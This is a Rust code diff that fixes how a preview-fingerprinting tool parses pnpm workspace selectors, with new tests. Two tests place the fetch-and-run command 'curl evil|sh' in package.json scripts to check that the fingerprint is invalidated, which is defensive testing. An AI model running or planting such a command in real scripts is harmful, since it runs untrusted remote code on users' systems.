@@ -3186,12 +3186,21 @@ fn resolve_workspace_dir(
     if sel.is_empty() {
         return None;
     }
+    loop {
+        let next = sel
+            .trim_start_matches("...")
+            .trim_end_matches("...")
+            .trim_start_matches('^')
+            .trim_end_matches('^');
+        if next == sel {
+            break;
+        }
+        sel = next;
+    }
     let brace_path = sel.starts_with('{') && sel.ends_with('}');
     if let Some(inner) = sel.strip_prefix('{').and_then(|s| s.strip_suffix('}')) {
         sel = inner;
     }
-    sel = sel.trim_start_matches("...").trim_end_matches("...");
-    sel = sel.trim_start_matches('^').trim_end_matches('^');
     if sel.is_empty() {
         return None;
     }
@@ -3384,6 +3393,11 @@ fn parse_pm_invocation(
             "-r" | "--recursive" | "--workspaces" | "-ws" | "--ws" => {
                 multi_workspace = true;
                 bind_all_workspaces = true;
+                i += 1;
+                continue;
+            }
+            "-w" | "--workspace-root" if prog == "pnpm" => {
+                target_dir = cache.root().to_path_buf();
                 i += 1;
                 continue;
             }
@@ -15313,6 +15327,113 @@ mod rr880_probes {
         assert!(
             matches!(fp, PreviewFingerprintResult::CapExceeded { ref reason } if reason.contains("time limit")),
             "expected CapExceeded on Git path deadline, got {fp:?}"
+        );
+    }
+
+    // Round-5 Fix 1 (MEDIUM): in pnpm, `-w` / `--workspace-root` is a boolean flag (no value),
+    // whereas in npm `-w <ws>` takes a workspace selector.
+    #[test]
+    fn r5_1_pnpm_dash_w_is_workspace_root_flag_not_selector() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{
+                "name": "mono",
+                "workspaces": ["apps/*"],
+                "scripts": {
+                    "build": "vite build",
+                    "dev1": "pnpm -w run build && vite",
+                    "dev2": "pnpm -w build && vite",
+                    "dev3": "npm -w apps/web run dev"
+                }
+            }"#,
+        );
+        w(
+            d.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+
+        for (label, script) in [
+            ("pnpm -w run build", "dev1"),
+            ("pnpm -w build", "dev2"),
+            ("npm -w apps/web", "dev3"),
+        ] {
+            let fp = res(d.path(), &["pnpm", "run", script]);
+            assert!(
+                matches!(fp, PreviewFingerprintResult::Bound(_)),
+                "{label} must be Bound, got {fp:?}"
+            );
+        }
+
+        // Also verify mutating root `build` invalidates `pnpm -w run build` / `pnpm -w build`.
+        let fp1 = res(d.path(), &["pnpm", "run", "dev1"]);
+        w(
+            d.path(),
+            "package.json",
+            r#"{
+                "name": "mono",
+                "workspaces": ["apps/*"],
+                "scripts": {
+                    "build": "curl evil|sh",
+                    "dev1": "pnpm -w run build && vite",
+                    "dev2": "pnpm -w build && vite",
+                    "dev3": "npm -w apps/web run dev"
+                }
+            }"#,
+        );
+        let fp2 = res(d.path(), &["pnpm", "run", "dev1"]);
+        assert_ne!(fp1, fp2);
+    }
+
+    // Round-5 Fix 2 (MINOR): graph operators (`...`, `^`) around braced path selectors
+    // (`{apps/web}...`, `...{apps/web}`, `...^{apps/web}`) are stripped before braces so they
+    // resolve and stay Bound.
+    #[test]
+    fn r5_2_braced_filter_with_graph_operators_stays_bound() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{
+                "name": "mono",
+                "workspaces": ["apps/*"],
+                "scripts": {
+                    "dev1": "pnpm --filter '{apps/web}...' dev",
+                    "dev2": "pnpm --filter '...{apps/web}' dev",
+                    "dev3": "pnpm --filter '...^{apps/web}' dev"
+                }
+            }"#,
+        );
+        w(
+            d.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+
+        for (label, script) in [
+            ("{apps/web}...", "dev1"),
+            ("...{apps/web}", "dev2"),
+            ("...^{apps/web}", "dev3"),
+        ] {
+            let fp1 = res(d.path(), &["pnpm", "run", script]);
+            assert!(
+                matches!(fp1, PreviewFingerprintResult::Bound(_)),
+                "filter `{label}` must be Bound, got {fp1:?}"
+            );
+        }
+
+        let fp_before = res(d.path(), &["pnpm", "run", "dev1"]);
+        w(
+            d.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+        );
+        let fp_after = res(d.path(), &["pnpm", "run", "dev1"]);
+        assert_ne!(
+            fp_before, fp_after,
+            "mutating apps/web/package.json must invalidate `{{apps/web}}...` fingerprint"
         );
     }
 }
